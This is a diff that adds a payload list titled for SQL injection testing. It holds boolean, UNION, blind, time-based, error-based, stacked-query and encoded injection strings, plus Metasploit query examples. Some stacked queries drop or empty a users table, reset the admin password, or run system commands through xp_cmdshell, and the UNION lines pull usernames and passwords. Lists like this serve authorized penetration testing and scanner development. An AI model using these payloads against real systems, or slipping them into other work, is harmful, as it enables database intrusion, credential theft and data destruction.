@@ -1,0 +1,122 @@
+SQL Injection Payloads for Testing
+====================================
+
+BASIC SQL INJECTION:
+--------------------
+' OR '1'='1
+' OR '1'='1'--
+' OR '1'='1'/*
+') OR ('1'='1
+' OR 1=1--
+' OR 1=1#
+' OR 1=1/*
+') OR ('1'='1'--
+' OR 'x'='x
+' OR 'x'='x'--
+' OR 'x'='x'/*
+') OR ('x'='x
+' OR 1=1 LIMIT 1--
+' OR 1=1 LIMIT 1#
+' OR 1=1 LIMIT 1/*
+
+UNION-BASED SQL INJECTION:
+--------------------------
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT 1,2,3--
+' UNION SELECT 1,2,3,4--
+' UNION SELECT 1,2,3,4,5--
+' UNION SELECT user(),database(),version()--
+' UNION SELECT @@version,user(),database()--
+' UNION SELECT table_name FROM information_schema.tables--
+' UNION SELECT column_name FROM information_schema.columns WHERE table_name='users'--
+' UNION SELECT username,password FROM users--
+
+BLIND SQL INJECTION (Boolean-based):
+------------------------------------
+' AND 1=1--
+' AND 1=2--
+' AND 'a'='a
+' AND 'a'='b
+' AND (SELECT SUBSTRING(@@version,1,1))='5'--
+' AND (SELECT SUBSTRING(@@version,1,1))='M'--
+' AND ASCII(SUBSTRING((SELECT database()),1,1))>64--
+' AND ASCII(SUBSTRING((SELECT database()),1,1))<128--
+
+TIME-BASED BLIND SQL INJECTION:
+-------------------------------
+'; WAITFOR DELAY '00:00:05'--
+'; WAITFOR DELAY '00:00:10'--
+'; WAITFOR DELAY '00:00:15'--
+' OR SLEEP(5)--
+' OR SLEEP(10)--
+' OR SLEEP(15)--
+' OR pg_sleep(5)--
+' OR pg_sleep(10)--
+' OR pg_sleep(15)--
+' OR (SELECT * FROM (SELECT(SLEEP(5)))a)--
+' OR (SELECT * FROM (SELECT(SLEEP(10)))a)--
+
+ERROR-BASED SQL INJECTION:
+---------------------------
+' AND (SELECT * FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--
+' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT version()), 0x7e))--
+' AND UPDATEXML(1, CONCAT(0x7e, (SELECT version()), 0x7e), 1)--
+' AND (SELECT * FROM (SELECT COUNT(*),CONCAT(database(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--
+
+STACKED QUERIES:
+----------------
+'; DROP TABLE users--
+'; DELETE FROM users--
+'; UPDATE users SET password='hacked' WHERE username='admin'--
+'; INSERT INTO users (username,password) VALUES ('origin','password')--
+'; EXEC xp_cmdshell('whoami')--
+'; EXEC xp_cmdshell('dir')--
+
+NO-QUOTES SQL INJECTION:
+------------------------
+1 OR 1=1
+1 OR 1=1--
+1 OR 1=1#
+1 OR 1=1/*
+1 OR 1=1 LIMIT 1--
+1 OR 1=1 LIMIT 1#
+1 OR 1=1 LIMIT 1/*
+
+ENCODED PAYLOADS:
+-----------------
+%27 OR %271%27=%271
+%27 OR %271%27=%271%27--
+%27 OR %271%27=%271%27%2F*
+%27%20OR%20%271%27=%271
+%27%20OR%20%271%27=%271%27--
+%27%20OR%20%271%27=%271%27%2F*
+
+BASE64 ENCODED:
+---------------
+JyBPUiAnMSc9JzE=
+JyBPUiAnMSc9JzEnLS0=
+JyBPUiAnMSc9JzEnLyo=
+
+FOR METASPLOIT SQL INJECTION MODULE:
+------------------------------------
+QUERY parameter examples:
+?QUERY=1' OR '1'='1
+?QUERY=1' OR '1'='1'--
+?QUERY=1' UNION SELECT NULL--
+?QUERY=1' AND SLEEP(5)--
+
+
+
+
+
+
+
+
+
+
+
+
+
+
